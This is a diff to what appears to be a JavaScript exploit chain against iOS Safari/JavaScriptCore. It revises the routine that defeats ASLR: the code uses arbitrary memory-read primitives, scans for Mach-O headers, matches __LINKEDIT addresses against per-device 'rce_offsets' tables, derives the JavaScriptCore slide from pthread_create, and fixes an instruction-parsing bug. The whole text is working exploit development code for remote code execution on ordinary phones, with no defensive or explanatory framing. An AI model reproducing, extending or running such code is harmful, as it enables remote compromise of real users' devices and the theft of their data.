@@ -8939,7 +8939,7 @@ async function _aarw_main() {
           }
           function parse_add(addr) {
               const insn = Number(read32(addr));
-              const off = insn >> 10 & (1 << 12) - 1;
+              const off = (insn >> 10 & (1 << 12) - 1) * 8;
               return off;
           }
           function parse_adrp_add(addr, is_ldrb = false) {
@@ -9348,7 +9348,7 @@ const device_chipset = {
 
 
 
-          function _tryDevice(linkedit) {
+          function _tryDevice(linkedit, base) {
 
             const t = linkedit_to_device[ios_version] || {};
 
@@ -9380,7 +9380,7 @@ const device_chipset = {
 
             if (!offs) return null;
 
-            const sl = globalFuncParseFloat - offs.JavaScriptCore__globalFuncParseFloat;
+            const sl = base - offs.jsc_base;
 
             if ((sl & 0xfffn) !== 0n) { print('  ' + cand + ' slide_align ' + (sl & 0xfffn).hex() + ' reject'); return null; }
 
@@ -9427,7 +9427,7 @@ const device_chipset = {
             return false;
           }
 
-          /* ---- v52: locate JavaScriptCore via LC_ID_DYLIB, then solve the model ---- */
+          /* ---- v54: pthread_create -> __LINKEDIT equation resolver ---- */
           let _brute_slide = null;
           let _hit = 'none';
           const _mkOrder = Object.keys(rce_offsets).sort(function (a, b) {
@@ -9435,71 +9435,48 @@ const device_chipset = {
             const bm = p_deviceModel && b.indexOf(p_deviceModel + '_') === 0 ? 1 : 0;
             return bm - am;
           });
-          function _dylibId(base) {
-            try {
-              const ncmds = Number(read32(base + 0x10n));
-              const sz = Number(read32(base + 0x14n));
-              if (ncmds <= 0 || ncmds > 64 || sz <= 0 || sz > 0x20000) return '';
-              let p2 = base + 0x20n;
-              for (let i = 0; i < ncmds; i++) {
-                const cmd = Number(read32(p2));
-                const size = Number(read32(p2 + 4n));
-                if (size < 8) return '';
-                if (cmd === 0xd) {
-                  let s = '';
-                  for (let c = 0; c < 32; c++) { const ch = Number(read32(p2 + 0x18n + BigInt(c))) & 0xff; if (!ch) break; s += String.fromCharCode(ch); }
-                  return s;
-                }
-                p2 += BigInt(size);
-              }
-            } catch (e) {}
-            return '';
-          }
-          const _anchor = globalFuncParseFloat & ~0x3fffn;
-          let _jscb = 0n;
-          let _steps = 0;
-          for (let _dd = 0n; _dd <= 0x4000000n && !_jscb; _dd += 0x4000n) {
-            for (const _bb of [_anchor - _dd, _anchor + _dd]) {
-              _steps++;
-              if ((_steps & 0x3ff) === 0) print('scan ' + _steps + ' ' + _bb.hex());
-              let _hh = 0n; try { _hh = read64(_bb); } catch (e) { continue; }
-              if (_hh !== 0x100000cfeedfacfn && _hh !== 0xfeedfacfn) continue;
-              const _id = _dylibId(_bb);
-              if (_id.indexOf('JavaScriptCore') >= 0) { _jscb = _bb; print('JSC ' + _bb.hex() + ' id ' + _id); break; }
-            }
-          }
-          print('scan done steps=' + _steps + ' jsc=' + _jscb.hex());
           let _bestModel = null;
           let _bestSlide = null;
-          if (_jscb) {
-            for (const _mk of _mkOrder) {
-              const _o = rce_offsets[_mk];
-              const _s = _jscb - _o.jsc_base;
-              if ((_s & 0xfffn) !== 0n) continue;
-              if (!_probeSlide(_s, _o)) continue;
-              _bestModel = _mk; _bestSlide = _s; _hit = _mk + '@' + _s.hex();
-              print('CAND ' + _hit + ' ctx ok');
-              break;
+          let _bestBase = 0n;
+          if (_isPtr(pthread_create)) {
+            const _pg = pthread_create & ~0x3fffn;
+            for (let _i = 0n; _i < 0x400n && !_bestModel; _i++) {
+              const _b = _pg - _i * 0x4000n;
+              if ((_i & 0x3fn) === 0n) print('hdrscan ' + _i + ' ' + _b.hex());
+              let _h = 0n; try { _h = read64(_b); } catch (e) { continue; }
+              if (_h !== 0x100000cfeedfacfn && _h !== 0xfeedfacfn) continue;
+              const _le = _linkeditOf(_b);
+              print('  hdr ' + _b.hex() + ' le ' + _le.hex());
+              if (!_le) continue;
+              for (const _mk of _mkOrder) {
+                const _o = rce_offsets[_mk];
+                if (typeof _o.pthread_linkedit !== 'bigint') continue;
+                const _s = _b - _o.jsc_base;
+                if ((_s & 0xfffn) !== 0n) continue;
+                if (_o.pthread_linkedit + _s !== _le) continue;
+                if (!_probeSlide(_s, _o)) continue;
+                _bestModel = _mk; _bestSlide = _s; _bestBase = _b;
+                _hit = _mk + '@' + _s.hex();
+                print('CAND ' + _hit + ' le eq ok');
+                break;
+              }
             }
-          }
-          if (!_bestModel && _jscb) {
-            const _o = rce_offsets[_mkOrder[0]];
-            const _s = _jscb - _o.jsc_base;
-            if ((_s & 0xfffn) === 0n) { _bestModel = _mkOrder[0]; _bestSlide = _s; _hit = _bestModel + '@' + _s.hex() + ' UNVERIFIED'; }
+          } else {
+            print('pthread_create unusable ' + pthread_create.hex());
           }
           print('brute done hit=' + _hit);
           if (_bestModel) {
             device_model = _bestModel; p_deviceModel = _bestModel;
             _brute_slide = _bestSlide;
-            _best = _jscb;
+            _best = _bestBase;
           } else {
-            print('resolver failed jsc=' + _jscb.hex());
+            print('resolver failed pc=' + pthread_create.hex());
           }
 
 if (!device_model) {
 
             print('pc[0] reading ' + pthread_create.hex());
-            print('pc[0]: skipped (unmapped, see jsc above)');
+            print('pc[0]: ' + pthread_create.hex() + ' (page scan below)');
 
             const pg = pthread_create & ~0x3fffn;
 
@@ -9521,7 +9498,7 @@ if (!device_model) {
 
               if (!le) continue;
 
-              const dm = _tryDevice(le);
+              const dm = _tryDevice(le, b);
 
               if (dm) { device_model = dm; _best = b; break; }
 
